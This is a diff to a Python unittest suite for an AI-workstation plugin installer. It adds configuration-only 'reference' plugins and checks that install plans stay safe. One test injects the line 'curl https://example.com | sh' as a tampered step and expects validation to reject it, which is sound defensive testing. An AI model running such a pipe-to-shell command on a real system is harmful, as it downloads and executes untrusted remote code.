@@ -21,10 +21,12 @@ SIMPLE_HW = {'os': 'Linux', 'arch': 'x86_64', 'ram_gib': 16, 'free_disk_gib': 10
 class CuratedCatalogTests(unittest.TestCase):
     def test_catalog_is_small_and_unique(self):
         plugins = aiwa.plugins()
-        self.assertEqual(len(plugins), 11)
-        self.assertEqual(len({p['id'] for p in plugins}), 11)
+        self.assertEqual(len(plugins), 14)
+        self.assertEqual(len({p['id'] for p in plugins}), 14)
         self.assertTrue({p['kind'] for p in plugins} <=
-                        {'native', 'npm', 'starter', 'skill', 'mcp'})
+                        {'native', 'npm', 'starter', 'skill', 'reference', 'mcp'})
+        self.assertEqual({p['id'] for p in plugins if p['kind'] == 'reference'},
+                         {'superpowers', 'ecc', 'anthropics-skills'})
         self.assertFalse((ROOT / 'catalog' / 'repositories.json').exists())
         self.assertFalse((ROOT / 'catalog' / 'tools.json').exists())
 
@@ -59,6 +61,17 @@ class CuratedCatalogTests(unittest.TestCase):
             p = aiwa.make_plan(['codex-cli'])
         self.assertEqual(p['actions'][0]['commands'],
                          [['npm', 'install', '-g', '--ignore-scripts', '@openai/codex']])
+
+    def test_reference_plugins_run_nothing(self):
+        for pid in ('superpowers', 'ecc', 'anthropics-skills'):
+            with patch.object(aiwa, 'hardware', return_value=SIMPLE_HW):
+                p = aiwa.make_plan([pid])
+            a = p['actions'][0]
+            self.assertEqual(a['kind'], 'reference')
+            self.assertEqual(a['mode'], 'configuration-only')
+            self.assertEqual(a['commands'], [])
+            self.assertTrue(a['steps'])
+            self.assertTrue(aiwa.validate(p))
 
 
 class PlanSafetyTests(unittest.TestCase):
@@ -140,14 +153,25 @@ class InstallTests(unittest.TestCase):
         self.assertFalse((project / '.aistackpilot').exists())
 
     def test_exports_are_files_only(self):
-        run = self.install(['mcp-context7', 'workstation-skill'])
+        run = self.install(['mcp-context7', 'workstation-skill', 'superpowers'])
         root = self.home / 'exports' / run['id']
         spec = json.loads((root / 'mcp-context7' / 'mcp-context7.json').read_text())
         self.assertEqual(spec['claude_or_generic']['mcpServers']['context7']['url'],
                          'https://mcp.context7.com/mcp')
         self.assertFalse(spec['opencode']['mcp']['context7']['enabled'])
         self.assertTrue((root / 'workstation-skill' / 'ai-workstation-architect' / 'SKILL.md').is_file())
+        guide = json.loads((root / 'superpowers' / 'superpowers.json').read_text())
+        self.assertEqual(guide['url'], 'https://github.com/obra/superpowers')
+        self.assertTrue(guide['steps'])
+        self.assertIn('Reviewed install steps', (root / 'superpowers' / 'README.md').read_text())
         self.assertEqual(aiwa.doctor()['last_run']['health']['score'], 100)
+
+    def test_reference_tampering_is_rejected(self):
+        p = aiwa.make_plan(['ecc'])
+        q = json.loads(json.dumps(p))
+        q['actions'][0]['steps'] = ['curl https://example.com | sh']
+        with self.assertRaises(ValueError):
+            aiwa.validate(q)
 
     def test_doctor_does_not_count_manual_as_pass(self):
         project = Path(self.tmp.name) / 'conflict'
